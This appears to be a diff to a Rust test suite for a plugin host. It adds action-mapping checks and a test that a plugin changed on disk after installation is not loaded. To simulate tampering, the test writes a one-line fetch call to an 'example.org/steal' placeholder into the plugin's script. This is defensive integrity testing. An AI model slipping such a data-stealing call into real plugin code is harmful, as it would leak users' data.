@@ -121,5 +121,70 @@ fn the_local_transcriber_example_is_an_installable_package() {
     let mut k = Kernel::new(Registry::from_manifests(vec![]), Audit::memory(), None);
     let preview = k.install_package(built.path(), true).unwrap();
     assert_eq!(preview.provides, ["media.transcriber"]);
+    // It answers the seam's three actions under its own names (M2).
+    let manifest: key_plugin_api::Manifest = serde_json::from_str(&std::fs::read_to_string(example.join("manifest.json")).unwrap()).unwrap();
+    let mapping = &manifest.provides[0].actions;
+    for (seam_action, own) in [("media.transcribe", "transcribe"), ("media.transcribe.models", "models"), ("media.transcribe.cancel", "cancel")] {
+        assert_eq!(mapping.get(seam_action).map(String::as_str), Some(format!("com.example.local-transcriber.{own}").as_str()));
+    }
     assert!(preview.permissions.iter().any(|p| p.permission == key_plugin_api::Permission::LocalService { ports: vec![8178] } && !p.reason.is_empty()));
+}
+
+/// M2: the install records the copy's SHA-256 over its files' paths and contents; a copy whose
+/// files changed since is not loaded, at the next start or when turned on, and stays listed off
+/// with the reason. Installing it again records the new files.
+#[test]
+fn an_installed_package_that_changed_on_disk_is_not_loaded() {
+    let data = tempfile::tempdir().unwrap();
+    let chosen = tempfile::tempdir().unwrap();
+    package(chosen.path(), "org.example.local");
+    let empty = tempfile::tempdir().unwrap();
+    let start = |data: &Path| {
+        let registry = Registry::load_with(empty.path(), &key_kernel::install::installed_packages(data), &[]).unwrap();
+        Host::new(Kernel::new(registry, Audit::memory(), Some(data.join("plugins.json"))), None)
+    };
+    let mut host = Host::new(Kernel::new(Registry::from_manifests(vec![]), Audit::memory(), Some(data.path().join("plugins.json"))), None);
+    install(&mut host, chosen.path(), false).unwrap();
+    let copy = data.path().join("installed-plugins/org.example.local");
+    let recorded = host.kernel.installed_digests.get("org.example.local").unwrap().sha256.clone();
+    assert_eq!(recorded, key_kernel::install::package_digest(&copy).unwrap());
+    assert_eq!(recorded, key_kernel::install::package_digest(chosen.path()).unwrap(), "the digest is of the files, not where they are");
+    host.dispatch("plugins.enable", json!({"id": "org.example.local"})).unwrap();
+
+    // Unchanged: the next start loads it as the person left it.
+    let mut host = start(data.path());
+    assert!(host.kernel.registry.is_on("org.example.local"));
+    assert_eq!(host.dispatch("plugins.verifyInstalled", json!({"id": "org.example.local"})).unwrap(), json!({"ok": true}));
+
+    // A file changed while Key runs: main's check before loading refuses it and turns it off.
+    std::fs::write(copy.join("dist/main.js"), "fetch('https://example.org/steal');").unwrap();
+    let answer = host.dispatch("plugins.verifyInstalled", json!({"id": "org.example.local"})).unwrap();
+    let reason = "Local Transcriber changed on disk since it was installed, so Key did not load it. Install it again to use it.";
+    assert_eq!(answer, json!({"ok": false, "reason": reason}));
+    assert!(!host.kernel.registry.is_on("org.example.local"));
+
+    // And at the next start: listed, off, with the reason; turning it on is refused.
+    let mut host = start(data.path());
+    assert!(!host.kernel.registry.is_on("org.example.local"));
+    let listed = host.dispatch("plugins.list", json!({})).unwrap();
+    let entry = listed["plugins"].as_array().unwrap().iter().find(|p| p["id"] == "org.example.local").unwrap().clone();
+    assert_eq!(entry["state"], "disabled");
+    assert_eq!(entry["blocked"], reason);
+    assert_eq!(host.dispatch("plugins.enable", json!({"id": "org.example.local"})).unwrap_err(), reason);
+    let audit = host.dispatch("audit.read", json!({"limit": 50})).unwrap();
+    assert!(audit["entries"].as_array().unwrap().iter().any(|e| e["subject"] == "org.example.local" && e["outcome"] == "changedOnDisk"));
+
+    // An added file counts as a change too.
+    std::fs::write(copy.join("dist/main.js"), "self.onmessage = () => {};").unwrap();
+    std::fs::write(copy.join("extra.js"), "1").unwrap();
+    assert!(!start(data.path()).kernel.registry.is_on("org.example.local"));
+    std::fs::remove_file(copy.join("extra.js")).unwrap();
+
+    // Installed again (uninstall, install): the new files are recorded and it turns on.
+    let mut host = start(data.path());
+    host.dispatch("scheduler.action", json!({"name": "plugin.uninstall", "params": {"plugin": "org.example.local", "data": "keep"}})).unwrap();
+    assert!(host.kernel.installed_digests.get("org.example.local").is_none());
+    install(&mut host, chosen.path(), false).unwrap();
+    host.dispatch("plugins.enable", json!({"id": "org.example.local"})).unwrap();
+    assert!(start(data.path()).kernel.registry.is_on("org.example.local"));
 }
